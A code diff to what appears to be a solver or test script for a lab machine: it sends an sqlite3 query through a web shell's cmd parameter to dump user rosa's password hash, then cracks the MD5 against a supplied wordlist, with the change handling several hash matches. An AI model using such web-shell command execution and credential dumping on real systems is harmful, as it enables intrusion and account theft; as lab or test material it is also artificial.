@@ -148,15 +148,17 @@ def main():
         hash_output = requests.get(shell, params={
             "cmd": "sqlite3 /databases/cat.db \"SELECT password FROM users WHERE username='rosa';\""
         }, timeout=20).text
-        hashes = re.findall(r"(?i)\b[a-f0-9]{32}\b", hash_output)
-        if len(hashes) != 1:
-            raise RuntimeError("could not extract exactly one Rosa password hash from SQLite")
-        rosa_hash = hashes[0].lower()
+        hashes = list(dict.fromkeys(value.lower() for value in re.findall(r"(?i)\b[a-f0-9]{32}\b", hash_output)))
+        if not hashes:
+            raise RuntimeError("SQLite response did not contain a password hash")
+        candidates = [value.strip() for value in Path("/opt/cat-tests/cat-passwords.txt").read_text().splitlines() if value.strip()]
         rosa_password = None
-        for candidate in Path("/opt/cat-tests/cat-passwords.txt").read_text().splitlines():
-            candidate = candidate.strip()
-            if candidate and hashlib.md5(candidate.encode()).hexdigest() == rosa_hash:
-                rosa_password = candidate
+        for rosa_hash in hashes:
+            for candidate in candidates:
+                if hashlib.md5(candidate.encode()).hexdigest() == rosa_hash:
+                    rosa_password = candidate
+                    break
+            if rosa_password:
                 break
         if not rosa_password:
             raise RuntimeError("Rosa's SQLite hash was not recovered with the supplied offline wordlist")
